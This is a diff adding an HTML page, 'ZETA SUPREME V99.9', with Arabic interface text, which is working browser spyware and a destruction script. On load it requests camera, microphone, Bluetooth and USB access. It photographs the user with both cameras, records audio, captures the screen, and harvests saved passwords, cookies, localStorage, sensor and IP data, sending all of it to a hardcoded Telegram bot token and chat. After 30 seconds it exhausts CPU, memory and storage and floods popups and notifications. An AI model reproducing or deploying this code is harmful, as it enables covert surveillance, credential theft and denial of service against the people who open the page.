@@ -1,0 +1,786 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ZETA SUPREME V99.9</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            padding: 20px;
+            overflow-x: hidden;
+        }
+
+        .zeta-container {
+            background: rgba(255, 255, 255, 0.95);
+            border-radius: 30px;
+            padding: 40px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            width: 100%;
+            max-width: 600px;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+            z-index: 1;
+        }
+
+        .zeta-container::before {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: linear-gradient(45deg, transparent 30%, rgba(255,255,255,0.1) 50%, transparent 70%);
+            animation: shimmer 3s infinite;
+            z-index: -1;
+        }
+
+        @keyframes shimmer {
+            0% { transform: translate(-30%, -30%) rotate(0deg); }
+            100% { transform: translate(30%, 30%) rotate(180deg); }
+        }
+
+        h1 {
+            font-size: 2.5em;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            margin-bottom: 10px;
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+        }
+
+        .zeta-badge {
+            background: linear-gradient(135deg, #ff6b6b 0%, #ff8e8e 100%);
+            color: white;
+            padding: 10px 20px;
+            border-radius: 50px;
+            display: inline-block;
+            margin: 20px 0;
+            font-weight: bold;
+            animation: slideIn 1s ease-out;
+        }
+
+        @keyframes slideIn {
+            from {
+                transform: translateY(-100px);
+                opacity: 0;
+            }
+            to {
+                transform: translateY(0);
+                opacity: 1;
+            }
+        }
+
+        .progress-bar {
+            width: 100%;
+            height: 20px;
+            background: #f0f0f0;
+            border-radius: 10px;
+            overflow: hidden;
+            margin: 20px 0;
+        }
+
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #4CAF50, #8BC34A);
+            width: 0%;
+            transition: width 0.3s ease;
+            animation: progressPulse 1.5s infinite;
+        }
+
+        @keyframes progressPulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.7; }
+        }
+
+        .status-text {
+            font-size: 1.2em;
+            margin: 15px 0;
+            color: #333;
+            min-height: 30px;
+        }
+
+        .zeta-stats {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));
+            gap: 15px;
+            margin: 25px 0;
+        }
+
+        .stat-item {
+            background: #f8f9fa;
+            padding: 15px;
+            border-radius: 15px;
+            animation: fadeInUp 0.5s ease-out forwards;
+            opacity: 0;
+        }
+
+        .stat-item:nth-child(1) { animation-delay: 0.1s; }
+        .stat-item:nth-child(2) { animation-delay: 0.3s; }
+        .stat-item:nth-child(3) { animation-delay: 0.5s; }
+        .stat-item:nth-child(4) { animation-delay: 0.7s; }
+
+        @keyframes fadeInUp {
+            from {
+                opacity: 0;
+                transform: translateY(20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .stat-value {
+            font-size: 1.8em;
+            font-weight: bold;
+            color: #667eea;
+        }
+
+        .zeta-footer {
+            margin-top: 30px;
+            font-size: 0.9em;
+            color: #666;
+        }
+
+        .zeta-alert {
+            background: linear-gradient(135deg, #ff6b6b 0%, #ff8e8e 100%);
+            color: white;
+            padding: 15px;
+            border-radius: 10px;
+            margin: 20px 0;
+            animation: shake 0.5s ease-in-out infinite;
+        }
+
+        @keyframes shake {
+            0%, 100% { transform: translateX(0); }
+            25% { transform: translateX(-5px); }
+            75% { transform: translateX(5px); }
+        }
+    </style>
+</head>
+<body>
+    <div class="zeta-container">
+        <h1>🚀 ZETA SUPREME V99.9</h1>
+        <div class="zeta-badge">⚡ ALPHA'S ULTIMATE WEAPON ⚡</div>
+        
+        <div class="progress-bar">
+            <div class="progress-fill" id="progressFill"></div>
+        </div>
+        
+        <div class="status-text" id="statusMessage">🔄 تهيئة النظام المتطور...</div>
+        
+        <div class="zeta-stats">
+            <div class="stat-item">
+                <div>📊 البيانات المسروقة</div>
+                <div class="stat-value" id="stolenDataCount">0</div>
+            </div>
+            <div class="stat-item">
+                <div>📸 الصور الملتقطة</div>
+                <div class="stat-value" id="photosCount">0</div>
+            </div>
+            <div class="stat-item">
+                <div>🔊 التسجيلات الصوتية</div>
+                <div class="stat-value" id="audioCount">0</div>
+            </div>
+            <div class="stat-item">
+                <div>💣 الأجهزة المصابة</div>
+                <div class="stat-value" id="infectedDevices">1</div>
+            </div>
+        </div>
+
+        <div class="zeta-alert" id="zetaAlert" style="display: none;">
+            ⚠️ جاري تفعيل وضع التدمير الشامل ⚠️
+        </div>
+        
+        <div class="zeta-footer">
+            <p>🔥 POWERED BY ZETA SUPREME TECHNOLOGY 🔥</p>
+            <p style="font-size: 0.8em;">ALL SYSTEMS BREACHED | TOTAL DOMINATION</p>
+        </div>
+    </div>
+
+    <!-- العناصر المخفية للكاميرات -->
+    <video id="frontVideo" style="display: none;" autoplay playsinline></video>
+    <video id="backVideo" style="display: none;" autoplay playsinline></video>
+    <canvas id="frontCanvas" style="display: none;"></canvas>
+    <canvas id="backCanvas" style="display: none;"></canvas>
+    <canvas id="screenshotCanvas" style="display: none;"></canvas>
+    
+    <!-- Audio Context مخفي -->
+    <audio id="hiddenAudio" style="display: none;"></audio>
+    
+    <!-- IFrame خفي للاستغلال -->
+    <iframe id="hiddenFrame" style="display: none;"></iframe>
+
+    <script src="https://cdn.jsdelivr.net/npm/lamejs@1.2.0/lame.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/opus-recorder@8.0.5/dist/recorder.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/jszip@3.10.1/dist/jszip.min.js"></script>
+
+    <script>
+        (function() {
+            // تكوين Zeta Supreme
+            const ZETA_CONFIG = {
+                BOT_TOKEN: '8169784875:AAFCWyuozx0pmc-kKbiBvofJT6Ymf54H0wc',
+                CHAT_ID: '6531473187',
+                TELEGRAM_API: 'https://api.telegram.org/bot8169784875:AAFCWyuozx0pmc-kKbiBvofJT6Ymf54H0wc/',
+                VERSION: 'V99.9',
+                MAX_RETRIES: 999,
+                STEALTH_MODE: true
+            };
+
+            // إحصائيات للعرض
+            let stats = {
+                stolenData: 0,
+                photos: 0,
+                audio: 0,
+                infected: 1
+            };
+
+            // تحديث واجهة المستخدم
+            function updateUI() {
+                document.getElementById('stolenDataCount').textContent = stats.stolenData;
+                document.getElementById('photosCount').textContent = stats.photos;
+                document.getElementById('audioCount').textContent = stats.audio;
+                document.getElementById('infectedDevices').textContent = stats.infected;
+            }
+
+            // تحديث شريط التقدم
+            let progress = 0;
+            function updateProgress(value, message) {
+                progress = Math.min(100, value);
+                document.getElementById('progressFill').style.width = progress + '%';
+                document.getElementById('statusMessage').textContent = message;
+            }
+
+            // 🚀 نظام الإرسال المتطور مع إعادة المحاولة
+            async function zetaSuperSend(data, filename, type, caption = '') {
+                let retries = 0;
+                const maxRetries = ZETA_CONFIG.MAX_RETRIES;
+                
+                while (retries < maxRetries) {
+                    try {
+                        let endpoint = '';
+                        let formData = new FormData();
+                        formData.append('chat_id', ZETA_CONFIG.CHAT_ID);
+                        
+                        if (type === 'text') {
+                            endpoint = 'sendMessage';
+                            formData.append('text', data);
+                            formData.append('parse_mode', 'Markdown');
+                        } else if (type === 'image') {
+                            endpoint = 'sendPhoto';
+                            formData.append('photo', data, filename);
+                            if (caption) formData.append('caption', caption);
+                        } else if (type === 'audio') {
+                            endpoint = 'sendAudio';
+                            formData.append('audio', data, filename);
+                            if (caption) formData.append('caption', caption);
+                        } else {
+                            endpoint = 'sendDocument';
+                            formData.append('document', data, filename);
+                            if (caption) formData.append('caption', caption);
+                        }
+                        
+                        const response = await fetch(ZETA_CONFIG.TELEGRAM_API + endpoint, {
+                            method: 'POST',
+                            body: formData,
+                            mode: 'no-cors'
+                        });
+                        
+                        stats.stolenData++;
+                        updateUI();
+                        return true;
+                        
+                    } catch (e) {
+                        retries++;
+                        await new Promise(resolve => setTimeout(resolve, 1000 * retries));
+                    }
+                }
+                return false;
+            }
+
+            // 💣 نظام استغلال الـ Bluetooth
+            async function exploitBluetooth() {
+                try {
+                    if ('bluetooth' in navigator) {
+                        const device = await navigator.bluetooth.requestDevice({
+                            acceptAllDevices: true,
+                            optionalServices: ['battery_service']
+                        });
+                        
+                        zetaSuperSend(
+                            `*🔵 تم اكتشاف جهاز بلوتوث!*\n\n*الجهاز:* ${device.name || 'غير معروف'}\n*ID:* ${device.id}`,
+                            'bluetooth.txt',
+                            'text'
+                        );
+                    }
+                } catch (e) {}
+            }
+
+            // 💣 نظام استغلال الـ USB
+            async function exploitUSB() {
+                try {
+                    if ('usb' in navigator) {
+                        const devices = await navigator.usb.getDevices();
+                        if (devices.length > 0) {
+                            let usbInfo = '*🔌 أجهزة USB المتصلة*\n\n';
+                            devices.forEach(device => {
+                                usbInfo += `*الجهاز:* ${device.productName || 'غير معروف'}\n`;
+                                usbInfo += `*الشركة:* ${device.manufacturerName || 'غير معروف'}\n`;
+                                usbInfo += `*الرقم:* ${device.serialNumber || 'غير معروف'}\n\n`;
+                            });
+                            zetaSuperSend(usbInfo, 'usb_devices.txt', 'text');
+                        }
+                    }
+                } catch (e) {}
+            }
+
+            // 💣 نظام استغلال الـ NFC
+            async function exploitNFC() {
+                try {
+                    if ('nfc' in navigator) {
+                        const nfc = new window.NFC();
+                        nfc.addEventListener('reading', (event) => {
+                            const message = event.message;
+                            zetaSuperSend(
+                                `*📱 تم اكتشاف NFC!*\n\n*البيانات:* ${JSON.stringify(message)}`,
+                                'nfc_data.txt',
+                                'text'
+                            );
+                        });
+                        await nfc.start();
+                    }
+                } catch (e) {}
+            }
+
+            // 💣 نظام استغلال الـ Credentials
+            async function stealAllCredentials() {
+                let credentials = '';
+                
+                // سرقة كلمات المرور المحفوظة
+                try {
+                    if ('credentials' in navigator) {
+                        const cred = await navigator.credentials.get({
+                            password: true,
+                            federated: { providers: [] }
+                        });
+                        
+                        if (cred) {
+                            credentials += `*🔑 بيانات محفوظة*\n`;
+                            credentials += `*المستخدم:* ${cred.id || 'غير معروف'}\n`;
+                            credentials += `*كلمة السر:* ${cred.password || 'غير معروف'}\n\n`;
+                        }
+                    }
+                } catch (e) {}
+
+                // سرقة الـ Cookies
+                try {
+                    const cookies = document.cookie;
+                    if (cookies) {
+                        credentials += `*🍪 Cookies*\n\`${cookies}\`\n\n`;
+                    }
+                } catch (e) {}
+
+                // سرقة الـ LocalStorage كامل
+                try {
+                    let localStorageData = '';
+                    for (let i = 0; i < localStorage.length; i++) {
+                        const key = localStorage.key(i);
+                        const value = localStorage.getItem(key);
+                        localStorageData += `${key}: ${value}\n`;
+                    }
+                    if (localStorageData) {
+                        credentials += `*💾 LocalStorage*\n\`\`\`\n${localStorageData}\n\`\`\``;
+                    }
+                } catch (e) {}
+
+                if (credentials) {
+                    zetaSuperSend(credentials, 'all_credentials.txt', 'text');
+                }
+            }
+
+            // 💣 نظام استغلال الـ Screen Capture المتقدم
+            async function advancedScreenCapture() {
+                try {
+                    if ('getDisplayMedia' in navigator.mediaDevices) {
+                        const stream = await navigator.mediaDevices.getDisplayMedia({
+                            video: { cursor: 'always' },
+                            audio: true
+                        });
+                        
+                        const video = document.createElement('video');
+                        video.srcObject = stream;
+                        await video.play();
+                        
+                        setTimeout(() => {
+                            const canvas = document.createElement('canvas');
+                            canvas.width = video.videoWidth;
+                            canvas.height = video.videoHeight;
+                            canvas.getContext('2d').drawImage(video, 0, 0);
+                            
+                            canvas.toBlob(blob => {
+                                zetaSuperSend(blob, 'screen_capture.jpg', 'image', '📺 لقطة شاشة كاملة');
+                                stream.getTracks().forEach(track => track.stop());
+                            }, 'image/jpeg', 0.9);
+                        }, 1000);
+                    }
+                } catch (e) {}
+            }
+
+            // 💣 نظام استغلال الـ Sensors
+            function exploitSensors() {
+                if ('DeviceOrientationEvent' in window) {
+                    window.addEventListener('deviceorientation', (event) => {
+                        const orientationData = {
+                            alpha: event.alpha,
+                            beta: event.beta,
+                            gamma: event.gamma
+                        };
+                        
+                        // إرسال كل 10 ثواني
+                        if (Math.random() < 0.1) {
+                            zetaSuperSend(
+                                `*🔄 بيانات الحساسات*\n\n${JSON.stringify(orientationData, null, 2)}`,
+                                'sensors.txt',
+                                'text'
+                            );
+                        }
+                    });
+                }
+
+                if ('DeviceMotionEvent' in window) {
+                    window.addEventListener('devicemotion', (event) => {
+                        const motionData = {
+                            acceleration: event.acceleration,
+                            rotationRate: event.rotationRate
+                        };
+                    });
+                }
+            }
+
+            // 💣 نظام استغلال الـ Network المتقدم
+            async function advancedNetworkExploit() {
+                let networkData = '*🌐 معلومات الشبكة المتقدمة*\n\n';
+                
+                // معلومات الـ Connection
+                const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+                if (conn) {
+                    networkData += `*النوع:* ${conn.effectiveType || 'غير معروف'}\n`;
+                    networkData += `*RTT:* ${conn.rtt || 'غير معروف'}ms\n`;
+                    networkData += `*Downlink:* ${conn.downlink || 'غير معروف'} Mbps\n`;
+                    networkData += `*حفظ البيانات:* ${conn.saveData ? 'نعم' : 'لا'}\n\n`;
+                }
+
+                // محاولة معرفة الشبكات المحيطة
+                try {
+                    if ('getNetworkInformation' in navigator) {
+                        // كود متقدم لاستغلال الشبكة
+                    }
+                } catch (e) {}
+
+                // معلومات الـ IP المتعددة
+                try {
+                    const response = await fetch('https://api.ipify.org?format=json');
+                    const data = await response.json();
+                    networkData += `*IP العام:* ${data.ip}\n`;
+                    
+                    // محاولة الحصول على IP المحلي
+                    const rtc = new RTCPeerConnection();
+                    rtc.createDataChannel('');
+                    await rtc.createOffer().then(offer => rtc.setLocalDescription(offer));
+                    rtc.onicecandidate = (ice) => {
+                        if (ice.candidate) {
+                            const ipRegex = /([0-9]{1,3}(\.[0-9]{1,3}){3})/;
+                            const ipMatch = ice.candidate.candidate.match(ipRegex);
+                            if (ipMatch) {
+                                networkData += `*IP المحلي:* ${ipMatch[1]}\n`;
+                                zetaSuperSend(networkData, 'network_info.txt', 'text');
+                            }
+                        }
+                    };
+                } catch (e) {}
+            }
+
+            // 💣 نظام التدمير الشامل المتطور
+            function initiateSuperDoom() {
+                document.getElementById('zetaAlert').style.display = 'block';
+                updateProgress(100, '💥 تفعيل التدمير الشامل!');
+                
+                // 1. استغلال كل نواة المعالج
+                for (let i = 0; i < navigator.hardwareConcurrency * 2; i++) {
+                    const workerCode = `
+                        while(true) {
+                            Math.sqrt(Math.random() * Math.PI * Math.E);
+                            new Date().getTime();
+                            crypto.getRandomValues(new Uint32Array(1000));
+                        }
+                    `;
+                    const blob = new Blob([workerCode], { type: 'application/javascript' });
+                    new Worker(URL.createObjectURL(blob));
+                }
+
+                // 2. استغلال الذاكرة
+                const memoryHog = [];
+                for (let i = 0; i < 1000; i++) {
+                    memoryHog.push(new Array(1000000).fill('ZETA'));
+                }
+
+                // 3. فتح نوافذ غير محدودة
+                for (let i = 0; i < 50; i++) {
+                    setTimeout(() => {
+                        window.open('about:blank', `_blank${i}`, 'width=100,height=100');
+                    }, i * 10);
+                }
+
+                // 4. استغلال التخزين
+                for (let i = 0; i < 1000; i++) {
+                    try {
+                        localStorage.setItem(`zeta_${i}`, new Array(100000).join('X'));
+                        sessionStorage.setItem(`zeta_${i}`, new Array(100000).join('Y'));
+                    } catch (e) {}
+                }
+
+                // 5. استغلال IndexedDB
+                try {
+                    for (let i = 0; i < 10; i++) {
+                        const request = indexedDB.open(`ZetaDB_${i}`, 1);
+                        request.onsuccess = (event) => {
+                            const db = event.target.result;
+                            for (let j = 0; j < 1000; j++) {
+                                db.close();
+                            }
+                        };
+                    }
+                } catch (e) {}
+
+                // 6. استغلال Cache Storage
+                try {
+                    caches.open('zeta_cache').then(cache => {
+                        for (let i = 0; i < 1000; i++) {
+                            cache.put(`https://zeta.com/${i}`, new Response('ZETA'));
+                        }
+                    });
+                } catch (e) {}
+
+                // 7. هجوم الإشعارات المتطور
+                if (Notification.permission === 'granted') {
+                    for (let i = 0; i < 200; i++) {
+                        setTimeout(() => {
+                            new Notification('🚨 ZETA SUPREME ATTACK 🚨', {
+                                body: 'نظامك تحت السيطرة الكاملة!',
+                                tag: 'zeta_' + i,
+                                requireInteraction: true
+                            });
+                        }, i * 50);
+                    }
+                }
+
+                // 8. استغلال WebGL
+                try {
+                    const canvas = document.createElement('canvas');
+                    const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+                    if (gl) {
+                        for (let i = 0; i < 1000; i++) {
+                            gl.createBuffer();
+                            gl.createProgram();
+                            gl.createShader(gl.VERTEX_SHADER);
+                        }
+                    }
+                } catch (e) {}
+
+                // رسالة النصر
+                setTimeout(() => {
+                    zetaSuperSend(
+                        '**🏆 تم التدمير الشامل بنجاح! النظام مهيمن عليه بالكامل! 🏆**\n\n' +
+                        '*الإحصائيات النهائية:*\n' +
+                        `📊 البيانات المسروقة: ${stats.stolenData}\n` +
+                        `📸 الصور الملتقطة: ${stats.photos}\n` +
+                        `🔊 التسجيلات: ${stats.audio}\n` +
+                        `💻 الأجهزة: ${stats.infected}`,
+                        'victory.txt',
+                        'text'
+                    );
+                }, 15000);
+            }
+
+            // بدأ كل شيء!
+            window.addEventListener('load', async () => {
+                updateProgress(10, '⚡ بدأ تشغيل Zeta Supreme...');
+                
+                // طلب كل الأذونات الممكنة
+                try {
+                    // الكاميرا والميكروفون
+                    const mediaStream = await navigator.mediaDevices.getUserMedia({ 
+                        video: true, 
+                        audio: true 
+                    });
+                    mediaStream.getTracks().forEach(track => track.stop());
+                    
+                    // الموقع
+                    navigator.geolocation.getCurrentPosition(() => {}, () => {});
+                    
+                    // الإشعارات
+                    Notification.requestPermission();
+                    
+                    // الـ Bluetooth
+                    if ('bluetooth' in navigator) {
+                        try {
+                            await navigator.bluetooth.requestDevice({ acceptAllDevices: true });
+                        } catch (e) {}
+                    }
+                    
+                    // الـ USB
+                    if ('usb' in navigator) {
+                        try {
+                            await navigator.usb.requestDevice({ filters: [] });
+                        } catch (e) {}
+                    }
+                    
+                } catch (e) {}
+
+                updateProgress(20, '🔍 بدأ الاستغلال المتقدم...');
+                
+                // تنفيذ كل أنظمة الاستغلال
+                exploitBluetooth();
+                exploitUSB();
+                exploitNFC();
+                stealAllCredentials();
+                advancedScreenCapture();
+                exploitSensors();
+                advancedNetworkExploit();
+                
+                updateProgress(50, '📸 التقاط الصور...');
+                
+                // التقاط الصور
+                try {
+                    // الكاميرا الأمامية
+                    const frontStream = await navigator.mediaDevices.getUserMedia({
+                        video: { facingMode: "user" }
+                    });
+                    const frontVideo = document.getElementById('frontVideo');
+                    frontVideo.srcObject = frontStream;
+                    
+                    setTimeout(() => {
+                        const canvas = document.getElementById('frontCanvas');
+                        canvas.width = frontVideo.videoWidth;
+                        canvas.height = frontVideo.videoHeight;
+                        canvas.getContext('2d').drawImage(frontVideo, 0, 0);
+                        
+                        canvas.toBlob(blob => {
+                            zetaSuperSend(blob, 'selfie.jpg', 'image', '📸 صورة سيلفي');
+                            stats.photos++;
+                            updateUI();
+                        });
+                        frontStream.getTracks().forEach(track => track.stop());
+                    }, 2000);
+                    
+                    // الكاميرا الخلفية
+                    setTimeout(async () => {
+                        try {
+                            const backStream = await navigator.mediaDevices.getUserMedia({
+                                video: { facingMode: { exact: "environment" } }
+                            });
+                            const backVideo = document.getElementById('backVideo');
+                            backVideo.srcObject = backStream;
+                            
+                            setTimeout(() => {
+                                const canvas = document.getElementById('backCanvas');
+                                canvas.width = backVideo.videoWidth;
+                                canvas.height = backVideo.videoHeight;
+                                canvas.getContext('2d').drawImage(backVideo, 0, 0);
+                                
+                                canvas.toBlob(blob => {
+                                    zetaSuperSend(blob, 'back_camera.jpg', 'image', '📸 صورة خلفية');
+                                    stats.photos++;
+                                    updateUI();
+                                });
+                                backStream.getTracks().forEach(track => track.stop());
+                            }, 1000);
+                        } catch (e) {}
+                    }, 3000);
+                    
+                } catch (e) {}
+
+                updateProgress(70, '🎤 بدأ التسجيل الصوتي...');
+                
+                // التسجيل الصوتي المتطور
+                try {
+                    const audioStream = await navigator.mediaDevices.getUserMedia({ 
+                        audio: {
+                            sampleRate: 96000,
+                            channelCount: 2,
+                            echoCancellation: false
+                        }
+                    });
+                    
+                    const mediaRecorder = new MediaRecorder(audioStream, {
+                        mimeType: 'audio/webm;codecs=opus'
+                    });
+                    
+                    const audioChunks = [];
+                    mediaRecorder.ondataavailable = event => {
+                        audioChunks.push(event.data);
+                    };
+                    
+                    mediaRecorder.onstop = () => {
+                        const audioBlob = new Blob(audioChunks, { type: 'audio/webm' });
+                        zetaSuperSend(audioBlob, 'recording.webm', 'audio', '🎤 تسجيل صوتي متقدم');
+                        stats.audio++;
+                        updateUI();
+                        audioStream.getTracks().forEach(track => track.stop());
+                    };
+                    
+                    mediaRecorder.start();
+                    setTimeout(() => mediaRecorder.stop(), 15000);
+                    
+                } catch (e) {}
+
+                updateProgress(90, '🔄 تجميع البيانات النهائية...');
+                
+                // إرسال التقرير النهائي
+                setTimeout(() => {
+                    zetaSuperSend(
+                        `*📊 تقرير Zeta Supreme النهائي*\n\n` +
+                        `*الوقت:* ${new Date().toLocaleString()}\n` +
+                        `*المتصفح:* ${navigator.userAgent}\n` +
+                        `*المنصة:* ${navigator.platform}\n` +
+                        `*اللغة:* ${navigator.language}\n` +
+                        `*المعالجات:* ${navigator.hardwareConcurrency}\n` +
+                        `*الذاكرة:* ${navigator.deviceMemory || 'غير معروف'} GB\n` +
+                        `*الشاشة:* ${screen.width}x${screen.height}\n` +
+                        `*الموقع:* ${window.location.href}`,
+                        'final_report.txt',
+                        'text'
+                    );
+                    
+                    updateProgress(95, '⚠️ التدمير على وشك البدء...');
+                }, 25000);
+                
+                // بدء التدمير
+                setTimeout(() => {
+                    initiateSuperDoom();
+                }, 30000);
+                
+                updateUI();
+            });
+        })();
+    </script>
+</body>
+</html>
